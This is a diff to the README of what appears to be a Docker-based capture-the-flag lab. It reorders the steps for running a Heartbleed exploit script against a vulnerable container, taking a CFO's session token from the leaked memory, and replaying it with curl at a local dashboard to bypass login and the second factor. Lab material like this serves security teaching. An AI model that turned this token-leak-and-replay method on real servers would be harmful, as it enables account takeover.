@@ -28,16 +28,14 @@ their second factor**. The flag is on the hijacked dashboard.
   CFO's session is already active in its memory; you just need the token.
 
 ## Steps
+> Assumes the lab is already up. If not, see [docs/how-to-run.md](../../docs/how-to-run.md).
 ```bash
-# 1. bring the lab up (if it isn't already)
-docker compose up --build
-
-# 2. leak memory from the vulnerable server
-docker compose exec attacker python3 heartbleedExploit.py vulnerable
+# 1. leak memory from the vulnerable server
+docker compose run --rm attacker python3 heartbleedExploit.py vulnerable
 #    scan the ASCII column for session=<32 hex chars> — that's the live token
 #    run it a few times; it isn't in every over-read
 
-# 3. replay the token straight at the dashboard — no login form
+# 2. replay the token straight at the dashboard — no login form
 curl -s http://localhost:8090/dashboard -H 'Cookie: session=<leaked-token>'
 #    the response greets you as the CFO and prints the flag
 ```
